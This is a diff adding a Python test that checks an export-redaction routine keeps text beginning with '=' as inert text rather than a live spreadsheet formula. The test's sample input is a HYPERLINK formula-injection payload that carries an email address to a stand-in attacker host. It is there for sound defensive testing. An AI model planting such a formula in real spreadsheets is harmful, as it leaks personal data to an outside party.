@@ -444,6 +444,38 @@ def test_text_inside_a_formula_is_redacted_and_the_formula_kept() -> None:
     assert result["A3"].value == "=SUM(B1:B9)"
 
 
+def test_text_that_starts_with_an_equals_sign_stays_text() -> None:
+    """Scanned text such as a page title can start with "="; it must never run.
+
+    A renderer stores it as text (``its_review._put_text``). The redaction
+    pass used to decide by the first character, and openpyxl types a value
+    again when it is set, so text like this left the pass as a live formula
+    (found 2026-12-21, while building the LSA audit report).
+    """
+    workbook = Workbook()
+    sheet = workbook.active
+    assert sheet is not None
+    hostile = '=HYPERLINK("https://attacker.example/?to=jane@example.com","Open")'
+    sheet["A1"] = hostile
+    sheet["A1"].data_type = "s"
+    sheet["A2"] = "=1+1"
+    sheet["A2"].data_type = "s"
+    sheet["A3"] = "=SUM(B1:B9)"
+    buffer = io.BytesIO()
+    workbook.save(buffer)
+
+    redacted = redact_export(buffer.getvalue(), export_format="xlsx")
+
+    assert isinstance(redacted, bytes)
+    result = load_workbook(io.BytesIO(redacted))[workbook.sheetnames[0]]
+    assert result["A1"].data_type == "s"
+    assert result["A1"].value.startswith("=HYPERLINK(")
+    assert "jane@example.com" not in result["A1"].value
+    assert (result["A2"].data_type, result["A2"].value) == ("s", "=1+1")
+    # A real formula is still a formula.
+    assert (result["A3"].data_type, result["A3"].value) == ("f", "=SUM(B1:B9)")
+
+
 # --- PR #58 review: element locators are kept whole --------------------------------
 
 _LOCATOR = 'input[data-user="jane@example.com"]'
